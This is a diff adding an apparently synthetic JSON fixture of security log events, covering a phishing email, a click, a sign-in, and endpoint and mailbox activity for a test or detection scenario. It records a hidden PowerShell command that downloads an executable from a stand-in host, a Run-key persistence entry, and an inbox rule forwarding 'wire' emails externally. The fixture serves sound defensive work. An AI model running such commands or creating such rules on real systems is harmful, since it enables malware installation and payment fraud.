@@ -1,0 +1,62 @@
+[
+  {
+    "Timestamp": "2026-12-22T01:12:04Z",
+    "Table": "EmailEvents",
+    "SenderFromAddress": "billing@cont0so-invoices.example",
+    "RecipientEmailAddress": "ap-lead@contoso.example",
+    "Subject": "URGENT Overdue Invoice #9921",
+    "Url": "http://login-cont0so-invoices.example/auth",
+    "DeliveryAction": "Delivered"
+  },
+  {
+    "Timestamp": "2026-12-22T01:14:19Z",
+    "Table": "UrlClickEvents",
+    "AccountUpn": "ap-lead@contoso.example",
+    "Url": "http://login-cont0so-invoices.example/auth",
+    "ActionType": "ClickAllowed",
+    "IsClickedThrough": true
+  },
+  {
+    "Timestamp": "2026-12-22T01:18:45Z",
+    "Table": "SigninLogs",
+    "UserPrincipalName": "ap-lead@contoso.example",
+    "IPAddress": "198.51.100.77",
+    "Location": "Unknown-VPN",
+    "ResultType": "0",
+    "AppDisplayName": "Office 365 Exchange Online"
+  },
+  {
+    "Timestamp": "2026-12-22T01:21:02Z",
+    "Table": "DeviceProcessEvents",
+    "DeviceName": "WKSTN-AP-04",
+    "AccountName": "ap-lead",
+    "InitiatingProcessFileName": "winword.exe",
+    "FileName": "powershell.exe",
+    "ProcessCommandLine": "powershell.exe -nop -w hidden -c iwr http://203.0.113.55/svc.exe -OutFile C:\\Users\\Public\\svc.exe"
+  },
+  {
+    "Timestamp": "2026-12-22T01:21:18Z",
+    "Table": "DeviceRegistryEvents",
+    "DeviceName": "WKSTN-AP-04",
+    "ActionType": "RegistryValueSet",
+    "RegistryKey": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+    "RegistryValueName": "WinSvcHost",
+    "RegistryValueData": "C:\\Users\\Public\\svc.exe"
+  },
+  {
+    "Timestamp": "2026-12-22T01:22:05Z",
+    "Table": "DeviceNetworkEvents",
+    "DeviceName": "WKSTN-AP-04",
+    "RemoteIP": "203.0.113.55",
+    "RemotePort": 443,
+    "InitiatingProcessFileName": "svc.exe"
+  },
+  {
+    "Timestamp": "2026-12-22T01:25:30Z",
+    "Table": "CloudAppEvents",
+    "AccountUpn": "ap-lead@contoso.example",
+    "Application": "Microsoft Exchange Online",
+    "ActionType": "New-InboxRule",
+    "RawEventData": "ForwardTo=ext-drop@mail.example; SubjectContains=wire"
+  }
+]
